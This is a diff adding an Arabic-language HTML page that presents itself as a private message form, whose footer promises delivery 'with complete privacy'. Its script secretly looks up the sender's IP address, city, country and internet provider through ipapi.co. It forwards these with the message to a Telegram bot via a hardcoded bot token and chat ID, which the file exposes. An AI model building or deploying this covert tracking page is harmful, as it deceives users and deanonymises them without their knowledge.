@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>إرسال رسالة</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #fce4ec 0%, #f8bbd0 50%, #f48fb1 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .glass-card {
+            background: rgba(255, 255, 255, 0.85);
+            backdrop-filter: blur(10px);
+            padding: 2rem;
+            border-radius: 25px;
+            box-shadow: 0 15px 35px rgba(240, 98, 146, 0.2);
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+            border: 1px solid rgba(255, 255, 255, 0.5);
+        }
+
+        h2 { color: #d81b60; margin-bottom: 1.5rem; }
+
+        textarea {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #fce4ec;
+            border-radius: 15px;
+            box-sizing: border-box;
+            outline: none;
+            transition: 0.3s;
+            background: #fff;
+            font-size: 1rem;
+            resize: none;
+            height: 120px;
+            color: #880e4f;
+            margin-bottom: 1rem;
+        }
+
+        textarea:focus { border-color: #f06292; }
+
+        button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(to right, #f06292, #ec407a);
+            color: white;
+            border: none;
+            border-radius: 50px;
+            cursor: pointer;
+            font-size: 1.1rem;
+            font-weight: bold;
+            box-shadow: 0 5px 15px rgba(236, 64, 122, 0.3);
+        }
+
+        .footer-note { margin-top: 1rem; font-size: 0.8rem; color: #ad1457; opacity: 0.7; }
+    </style>
+</head>
+<body>
+
+<div class="glass-card">
+    <h2>أرسل رسالتك ✨</h2>
+    <textarea id="msgContent" placeholder="اكتب رسالتك هنا..."></textarea>
+    <button onclick="sendData()">إرسال الآن</button>
+    <div class="footer-note">سيتم تسليم رسالتك بكل خصوصية وجمال.</div>
+</div>
+
+<script>
+    async function sendData() {
+        const text = document.getElementById('msgContent').value;
+        const botToken = "7578637488:AAHeCS-Kij9JRgLmHMzWYJDC0sv6-HYluis"; // ضع توكن البوت هنا
+        const chatID = "6205062610";     // ضع الآيدي الخاص بك هنا
+
+        if (!text.trim()) {
+            alert("الرجاء كتابة رسالة أولاً 🌸");
+            return;
+        }
+
+        try {
+            // جلب الـ IP والموقع الجغرافي (الدولة والمدينة)
+            const geoRes = await fetch('https://ipapi.co/json/');
+            const geoData = await geoRes.json();
+
+            const userIP = geoData.ip;
+            const userCity = geoData.city;
+            const userCountry = geoData.country_name;
+            const userOrg = geoData.org; // شركة الإنترنت
+
+            // تنسيق الرسالة النهائية للبوت
+            const fullMessage = `
+📩 *رسالة جديدة واصلة:*
+"${text}"
+
+📍 *معلومات المرسل:*
+- الـ IP: \`${userIP}\`
+- الموقع: ${userCity}, ${userCountry}
+- الشبكة: ${userOrg}
+⏰ وقت الإرسال: ${new Date().toLocaleString('ar-EG')}
+            `;
+
+            const apiURL = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            const res = await fetch(apiURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatID,
+                    text: fullMessage,
+                    parse_mode: "Markdown"
+                })
+            });
+
+            if (res.ok) {
+                alert("تم الإرسال بنجاح! شكراً لك 🌸");
+                document.getElementById('msgContent').value = "";
+            }
+        } catch (error) {
+            alert("حدث خطأ في الاتصال، حاول مجدداً.");
+        }
+    }
+</script>
+
+</body>
+</html>
